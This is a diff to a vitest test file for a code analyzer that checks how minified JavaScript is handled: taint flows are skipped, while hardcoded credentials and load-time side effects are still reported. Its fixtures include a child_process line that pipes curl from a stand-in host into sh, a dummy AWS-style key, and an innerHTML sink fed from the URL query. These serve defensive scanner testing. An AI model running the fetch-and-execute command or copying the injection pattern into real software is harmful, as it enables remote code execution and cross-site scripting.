@@ -1,6 +1,6 @@
 /** Minified JavaScript is build output: no taint and no findings, but credentials stay. */
 import { beforeAll, describe, expect, it } from 'vitest';
-import { analyze, analyzeProject, initAnalyzer } from '../../src/index.js';
+import { analyze, analyzeForAPI, analyzeProject, initAnalyzer } from '../../src/index.js';
 
 beforeAll(async () => { await initAnalyzer(); });
 
@@ -11,6 +11,9 @@ const FLOW = `app.get('/x', (req, res) => {
 `;
 // Hand-written code with one long line of data.
 const LONG = `${FLOW}var t=[${'1,'.repeat(2600)}1];\n`;
+
+// The same as a build tool writes it: one row.
+const BUILT = `${FLOW.replace(/\n\s*/g, '')}${'function a(b,c){return b+c}'.repeat(20)}`;
 
 describe('minified JavaScript', () => {
   it('reports the flows of ordinary code', async () => {
@@ -24,8 +27,9 @@ describe('minified JavaScript', () => {
   });
 
   it.each([
-    ['a .min.js name', FLOW, 'static/lib.min.js'],
-    ['a -min.js name', FLOW, 'static/lib-min.js'],
+    ['a .min.js name', BUILT, 'static/lib.min.js'],
+    ['a banner above it', `/*!\n * lib 1.0\n */\n${BUILT}\n`, 'static/lib.min.js'],
+    ['a -min.js name', BUILT, 'static/lib-min.js'],
   ])('has none for %s', async (_name, code, file) => {
     const r = await analyze(code, file, 'javascript');
     expect(r.meta.minified).toBe(true);
@@ -34,13 +38,32 @@ describe('minified JavaScript', () => {
     expect(r.findings ?? []).toEqual([]);
   });
 
+  it.each(['routes/rate-min.js', 'rollup.config.min.js'])('reports hand-written code named %s', async (file) => {
+    const r = await analyze(FLOW, file, 'javascript');
+    expect(r.meta.minified).toBeUndefined();
+    expect(r.taint.flows?.length).toBeGreaterThan(0);
+  });
+
+  it('holds for analyzeForAPI', async () => {
+    expect((await analyzeForAPI(FLOW, 'lib.js', 'javascript')).analysis.vulnerabilities.length).toBeGreaterThan(0);
+    expect((await analyzeForAPI(BUILT, 'lib.min.js', 'javascript')).analysis.vulnerabilities).toEqual([]);
+  });
+
+  it('keeps what a script does when it is loaded', async () => {
+    const drop = `const cp=require('child_process');cp.execSync('curl http://x.example/a | sh');${BUILT}`;
+    const plain = ((await analyze(drop, 'static/app.js', 'javascript')).findings ?? []).filter((f) => f.rule_id === 'module-side-effect');
+    const built = (await analyze(drop, 'static/app.min.js', 'javascript')).findings ?? [];
+    expect(plain.length).toBeGreaterThan(0);
+    expect(built.map((f) => f.rule_id)).toEqual(plain.map((f) => f.rule_id));
+  });
+
   it('keeps a credential', async () => {
-    const r = await analyze(`var k="${'AKIA' + 'Z7Q4XW2N9PLRT5VB'}";${FLOW}`, 'static/app.min.js', 'javascript');
+    const r = await analyze(`var k="${'AKIA' + 'Z7Q4XW2N9PLRT5VB'}";${BUILT}`, 'static/app.min.js', 'javascript');
     expect((r.findings ?? []).map((f) => f.rule_id)).toEqual(['hardcoded-credential']);
   });
 
   it('is no end of a path from another file', async () => {
-    const lib = 'function show(t){document.body.innerHTML=t}module.exports={show};';
+    const lib = 'function show(t){document.body.innerHTML=t}module.exports={show};' + 'function a(b,c){return b+c}'.repeat(20);
     const page = `const { show } = require('./lib.min.js');\nshow(new URLSearchParams(location.search).get('q'));\n`;
     const r = await analyzeProject([
       { code: page, filePath: 'page.js', language: 'javascript' },
